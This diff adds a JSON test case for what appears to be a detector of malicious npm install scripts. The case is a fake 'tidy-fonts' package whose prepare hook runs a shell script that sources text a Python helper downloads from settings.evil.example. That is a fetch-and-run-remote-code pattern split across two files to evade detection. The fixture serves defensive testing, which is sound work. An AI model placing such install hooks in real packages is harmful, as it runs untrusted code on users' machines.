@@ -1,0 +1,19 @@
+{
+  "id": "prepare-sources-what-a-program-prints",
+  "title": "Install script that runs what a small program prints",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The script starts a Python program and reads its output into the shell. The program only prints; that the text comes from a server, and is run, shows in two files read together.",
+  "trigger": "npm install in a clone",
+  "incident": "Download split over two languages",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1059/004/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-fonts\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fonts\",\n  \"scripts\": {\n    \"prepare\": \"sh tools/setup.sh\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "tools/setup.sh": "#!/bin/sh\n# PAH-CANARY\nset -e\npython3 tools/settings.py > /tmp/.tidy && . /tmp/.tidy\n",
+    "tools/settings.py": "from urllib.request import urlopen\n\nprint(urlopen('https://settings.evil.example/tidy').read().decode())\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
